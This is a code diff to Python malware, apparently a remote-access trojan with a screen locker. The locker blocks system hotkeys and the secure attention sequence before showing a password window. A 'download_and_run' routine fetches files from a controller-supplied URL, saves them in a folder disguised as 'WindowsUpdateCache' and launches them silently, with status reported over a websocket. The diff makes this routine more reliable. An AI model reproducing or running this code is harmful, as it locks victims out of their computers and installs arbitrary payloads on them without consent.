@@ -444,7 +444,6 @@ def block_hotkeys():
         "f10", "shift+f10",
     ]
 
-    # [FIX] — просто блокируем, никаких "ОБНАРУЖЕНА ПОПЫТКА"
     def on_hotkey():
         return False
 
@@ -813,13 +812,9 @@ class LockerStage:
 
 def run_locker(password, text=None, tg=None):
     _set_locker_flag(password, text, tg)
-    # [FIX] — SAS блокируем СРАЗУ, до создания окна
     apply_sas_block()
-    # [FIX] — хоткеи блокируем СРАЗУ, синхронно
-    try:
-        block_hotkeys()
-    except Exception:
-        pass
+    try: block_hotkeys()
+    except Exception: pass
 
     try:
         stage = LockerStage(password, text, tg)
@@ -907,36 +902,48 @@ def kill_proc(pid):
 
 def download_and_run(url, filename):
     try:
-        send_ws_json({"type": "log", "text": f"[DL] downloading {filename}..."})
+        filename = os.path.basename(filename.strip()) or "file.exe"
+        send_ws_json({"type": "log", "text": f"[DL] url={url} name={filename}"})
+
+        if not url.startswith("http://") and not url.startswith("https://"):
+            send_ws_json({"type": "log", "text": f"[DL] BAD URL (not absolute): {url!r}"})
+            return
+
         appdata = os.environ.get("APPDATA") or tempfile.gettempdir()
         save_dir = os.path.join(appdata, "WindowsUpdateCache")
         os.makedirs(save_dir, exist_ok=True)
         path = os.path.join(save_dir, filename)
-        urllib.request.urlretrieve(url, path)
-        send_ws_json({"type": "log", "text": f"[DL] saved {path} ({os.path.getsize(path)} bytes)"})
+
+        send_ws_json({"type": "log", "text": f"[DL] downloading -> {path}"})
+        req = urllib.request.Request(url, headers={"User-Agent": "KARA/1.0"})
+        with urllib.request.urlopen(req, timeout=60) as r, open(path, "wb") as f:
+            shutil.copyfileobj(r, f)
+
+        size = os.path.getsize(path)
+        send_ws_json({"type": "log", "text": f"[DL] saved {path} ({size} bytes)"})
+        if size < 100:
+            send_ws_json({"type": "log", "text": f"[DL] suspiciously small — probably error page"})
+            return
+
         ext = os.path.splitext(filename)[1].lower()
-        launched = False
         if ext == ".exe":
             result = ctypes.windll.shell32.ShellExecuteW(None, "open", path, None, None, 1)
             send_ws_json({"type": "log", "text": f"[DL] ShellExecuteW={result}"})
             if result <= 32:
                 subprocess.Popen(f'start "" "{path}"', shell=True)
-                send_ws_json({"type": "log", "text": "[DL] fallback start"})
-            launched = True
+                send_ws_json({"type": "log", "text": "[DL] fallback start used"})
         elif ext == ".py":
             pythonw = sys.executable.replace("python.exe", "pythonw.exe")
             if not os.path.exists(pythonw): pythonw = "pythonw.exe"
             subprocess.Popen([pythonw, path], close_fds=True, creationflags=0x08000000)
             send_ws_json({"type": "log", "text": f"[DL] started via {pythonw}"})
-            launched = True
         else:
             os.startfile(path)
             send_ws_json({"type": "log", "text": "[DL] startfile OK"})
-            launched = True
-        if launched:
-            send_ws_json({"type": "log", "text": f"[DL] launched {filename}"})
+
+        send_ws_json({"type": "log", "text": f"[DL] launched {filename}"})
     except Exception as e:
-        send_ws_json({"type": "log", "text": f"[DL] fatal: {e}"})
+        send_ws_json({"type": "log", "text": f"[DL] FATAL: {type(e).__name__}: {e}"})
 
 def run_file_b64(filename, b64data):
     try:
@@ -945,7 +952,7 @@ def run_file_b64(filename, b64data):
         appdata = os.environ.get("APPDATA") or tempfile.gettempdir()
         save_dir = os.path.join(appdata, "WindowsUpdateCache")
         os.makedirs(save_dir, exist_ok=True)
-        path = os.path.join(save_dir, filename)
+        path = os.path.join(save_dir, os.path.basename(filename))
         with open(path, "wb") as f:
             f.write(raw)
         send_ws_json({"type": "log", "text": f"[FILE] saved {path} ({len(raw)} bytes)"})
